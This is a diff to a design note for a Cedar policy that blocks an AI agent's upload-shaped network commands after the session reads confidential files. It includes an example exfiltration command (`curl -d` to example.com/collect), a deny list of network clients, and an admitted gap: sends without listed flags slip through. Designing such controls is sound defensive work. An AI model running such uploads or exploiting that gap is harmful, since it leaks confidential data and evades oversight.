@@ -26,6 +26,11 @@ At this tier, blocking every network client would stop ordinary work such as rea
 API. Cedar cannot see direction of transfer, so the rule keys on the flags that make a command
 upload-shaped, and on clients that are bulk transfer by nature.
 
+Example: the agent reads a file marked confidential, such as an internal roadmap. The session now
+carries that mark. A later `curl -d payload=abc https://example.com/collect` sends a request body
+out, so it is blocked. A plain `curl https://example.com/api/status` only brings data in, so it
+still works. The same upload in a session that read nothing confidential is allowed.
+
 ## How it decides
 
 The label is the trajectory's high-water mark (`resource.label == Confidential`), so the
@@ -35,6 +40,10 @@ so each rule has one job (a scenario shows the egress rule deciding at the highe
 parser succeeded, the check is against `context.parse.program_flags` entries such as
 `curl:-d` and against `context.parse.programs`. If parsing failed, a conservative text fallback
 (`*curl*`, `*wget*`, `*scp *`, `*rsync*` and so on) denies any network client.
+
+Why built this way: there are two secrecy levels, and each has its own rule. The top level blocks
+all network clients. This lower level blocks only what looks like sending, so reading public pages
+keeps working. The trade-off is that a send without a listed flag can slip through.
 
 <Cedar/>
 
